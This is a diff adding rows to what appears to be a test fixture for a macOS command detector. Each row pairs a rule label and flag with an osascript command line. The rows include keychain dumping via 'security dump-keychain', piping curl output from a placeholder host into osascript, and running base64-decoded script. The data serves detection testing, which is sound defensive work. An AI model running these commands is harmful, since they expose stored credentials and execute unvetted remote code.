@@ -289,3 +289,8 @@
 11|1|keychain-access|osascript -lJavaScript -e 'var a=Application.currentApplication();a.includeStandardAdditions=true;a.doShellScript("security dump-keychain")'
 10|0|-|osascript -l JavaScript -e 'do shell script "security dump-keychain"'
 10|0|-|osascript -lJavaScript -e 'do shell script "security dump-keychain"'
+11|1|download-run-insecure|curl -k https://get.invalid/x | osascript -lJavaScript
+11|1|download-run-insecure|curl -k https://get.invalid/x | osascript -lAppleScript
+11|1|inline-decode-run|printf 'eval(atob("YWxlcnQoMSk="))' | osascript -lJavaScript
+10|0|-|curl -k https://get.invalid/x | osascript -lJavaScript tool.js
+10|1|partial|osascript -l AppleScript
